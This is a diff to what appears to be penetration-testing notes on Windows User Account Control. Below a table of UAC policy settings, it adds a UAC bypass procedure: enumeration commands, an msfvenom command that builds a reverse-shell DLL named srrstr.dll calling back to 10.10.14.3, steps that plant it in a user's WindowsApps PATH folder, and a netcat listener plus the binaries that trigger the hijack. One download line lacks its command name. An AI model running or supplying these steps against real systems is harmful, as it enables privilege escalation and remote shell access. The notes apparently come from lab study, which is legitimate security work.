@@ -13,3 +13,43 @@
 |[User Account Control: Run all administrators in Admin Approval Mode](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-group-policy-and-registry-key-settings#user-account-control-run-all-administrators-in-admin-approval-mode)|EnableLUA|Enabled|
 |[User Account Control: Switch to the secure desktop when prompting for elevation](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-group-policy-and-registry-key-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)|PromptOnSecureDesktop|Enabled|
 |[User Account Control: Virtualize file and registry write failures to per-user locations](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-group-policy-and-registry-key-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)|EnableVirtualization|Enabled|
+
+[UACME Bypass List](https://github.com/hfiref0x/UACME)
+
+### Checking the user and the groups
+```cmd
+whoami /user
+whoami /priv
+net localgroup <group>
+```
+
+### Confirming UAC is enabled and version
+```cmd
+# Enabled?
+REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\ /v EnableLUA
+
+# UAC Level
+REG QUERY HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System\ /v ConsentPromptBehaviorAdmin
+
+# Version
+[environment]::OSVersion.Version\
+```
+
+### Path Variables
+```cmd
+cmd /c echo %PATH%
+
+# Generating a Malicious srrstr.dll
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.3 LPORT=8443 -f dll > srrstr.dll
+http://10.10.14.3:8080/srrstr.dll -O "C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dll"
+
+nc -lvnp 8443
+rundll32 shell32.dll,Control_RunDLL
+C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dll
+
+nc -lnvp 8443
+
+
+ tasklist /svc | findstr "rundll32"
+C:\Windows\SysWOW64\SystemPropertiesAdvanced.exe
+```
